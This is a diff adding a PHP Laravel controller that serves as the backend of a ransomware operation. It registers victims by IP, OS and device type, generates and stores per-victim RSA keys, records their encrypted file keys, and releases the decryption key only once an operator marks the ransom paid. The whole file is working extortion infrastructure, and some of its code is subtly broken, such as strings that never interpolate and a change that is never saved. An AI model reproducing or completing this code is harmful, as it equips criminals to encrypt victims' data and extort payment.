@@ -1,0 +1,279 @@
+<?php
+
+namespace App\Http\Controllers;
+
+use Illuminate\Http\Request;
+use phpseclib\Crypt\RSA;
+use App\RansomWare;
+use Validator;
+
+class RansomWareController extends Controller
+{
+  
+  public function ransomWare(){
+      
+  	$ransoms = RansomWare::all();
+
+
+  	return view('user.ransomware', compact('ransoms'));
+  }
+
+  public function createRSAKeys(Request $request){
+      
+  	$validator = Validator::make($request->all(), [
+       
+     'publicIp' => 'required',
+     'device_type'=> 'required',
+     'os' => 'required'
+
+  	], $this->errors());
+  
+ 
+      if($validator->fails()){
+        return response()->json([
+           
+          'message' => $validator->messages()->all()
+
+        ],422);
+      }
+
+
+      $command = escapeshellcmd(base_path().'/keys.py');
+      $v = 'python3'.' '.base_path().'/keys.py 2>&1';
+      $output = exec($v, $all);
+
+      $str = implode($all);
+
+      // print($str)
+
+      $pos = strpos($str, '-----BEGIN RSA PRIVATE');
+
+      $privatekey = substr($str, $pos, -1);
+
+      $publickey = substr($str, 0, $pos);
+    
+    	RansomWare::create([
+
+        'publickey' => $publickey,
+        'privatekey' => $privatekey,
+        'publicIp' => $request->publicIp,
+        'os' => $request->os,
+        'device_type' => $request->device_type,
+
+    	]);
+
+		 return $publickey;
+
+    
+  }
+
+  public function updateFernet(Request $request){
+
+    $ransom = RansomWare::where('publickey', $request->publickey)->first();
+
+    if(RansomWare::where('publickey', $request->publickey)->exists()){
+
+     $ransom->enc_fernet_key = $request->enc_fernet_key;
+
+     $ransom->is_encrypted = 1;
+
+     $ransom->save();
+
+     return response()->json('Key Updated');
+
+    }
+
+    return response()->json('Key not available');
+  }
+
+  public function errors(){
+       
+    return [
+      'publicIp.required' => 'The public Ip is required',
+      'device_type.required'=> 'The device Type is required',
+      'os.required'=> 'The OS Type is required',
+    ]; 
+
+  }
+
+
+
+  public function isPaid(Request $request){
+
+		
+    $validator = Validator::make($request->all(), [
+       
+     'enc_fernet_key' => 'required',
+    
+    ], [
+
+      'enc_fernet_key.required' => 'The key is required'
+
+    ]);
+  
+ 
+    if($validator->fails()){
+
+      return response()->json([
+         
+        'message' => $validator->messages()->all()
+
+      ],422);
+    }
+
+    
+  	$ransom = RansomWare::where('enc_fernet_key', $request->enc_fernet_key)->first();
+
+    if(RansomWare::where('enc_fernet_key', $request->enc_fernet_key)->exists()){
+
+    	if($ransom->isPaid == 1 || $ransom->isPaid == '1'){
+    
+        $v = 'python3'.' '.base_path().'/decrypt.py 2>&1'.' '.'{$ransom->enc_fernet_key}'.' '.'{$ransom->privatekey}';
+
+        $output = exec($v, $value);
+                  
+        return response()->json([
+
+         'status' => 'Paid',
+
+         'fernetkey' => $value
+
+        ]);
+
+    	}
+
+      return response()->json([
+
+       'status' => 'Not Paid',
+
+      ]);
+    }  
+
+
+  	return response()->json([
+         
+      'status' => 'Not available'
+
+  	]);
+  }
+
+  public function decrypted(Request $request){
+
+
+    $validator = Validator::make($request->all(), [
+       
+     'enc_fernet_key' => 'required',
+    
+    ], [
+
+      'enc_fernet_key.required' => 'The key is required'
+
+    ]);
+  
+ 
+    if($validator->fails()){
+
+      return response()->json([
+         
+        'message' => $validator->messages()->all()
+
+      ],422);
+    }
+
+  
+
+
+    $ransom = RansomWare::where('enc_fernet_key', $request->enc_fernet_key)->first();
+
+    if(RansomWare::where('enc_fernet_key', $request->enc_fernet_key)->exists()){
+
+
+      $ransom->is_encrypted = 0;
+                
+      return response()->json(['ok']);
+
+    }
+
+    return response()->json(['Bad Response']);
+    
+  }
+
+   //makes the ransom paid
+    public function paid($id){
+
+        $ransom = RansomWare::find($id);
+
+        $ransom->isPaid = 1;
+
+        $ransom->save();
+
+        return redirect()->back()->with('status', 'Marked as Paid');
+    }
+
+    public function notPaid($id){
+
+        $ransom = RansomWare::find($id);
+
+        $ransom->isPaid = 0;
+
+        $ransom->save();
+
+        return redirect()->back()->with('status', 'Marked as Not Paid');
+    }
+
+    // public function all(){
+
+    //   $ransom = RansomWare::all();
+
+    //   return response()->json([
+        
+    //     'data',
+    //     'kalu'
+
+    //   ]);
+
+
+
+    // }
+
+    // public function test(){
+      
+
+    //   $command = escapeshellcmd(base_path().'/keys.py');
+    //   $v = 'python3'.' '.base_path().'/decrypt.py 2>&1'.' '.'333'.' '.'222';
+    //   $output = exec($v, $value);
+
+    //   print(implode($value));
+                  
+    //   // $rsa = new RSA();
+    //   // //   // creating keys 
+    //   // // $keys = $rsa->createKey(2048);
+    //   // // // extracting the keys
+      
+
+      
+    //   // $command = escapeshellcmd(base_path().'/keys.py');
+    //   // $v = 'python3'.' '.base_path().''.'/keys.py 2>&1';
+    //   // $output = exec($v, $all);
+
+    //   // $str = implode($all);
+
+    //   // // print($str)
+
+    //   // $pos = strpos($str, '-----BEGIN RSA PRIVATE');
+
+    //   // $privatekey = substr($str, $pos, -1);
+
+    //   // $publickey = substr($str, 0, $pos);
+
+    //   // print($publickey);
+
+    //   // print('\n');
+
+    //   // print($privatekey);
+
+      
+
+    // }
+
+}
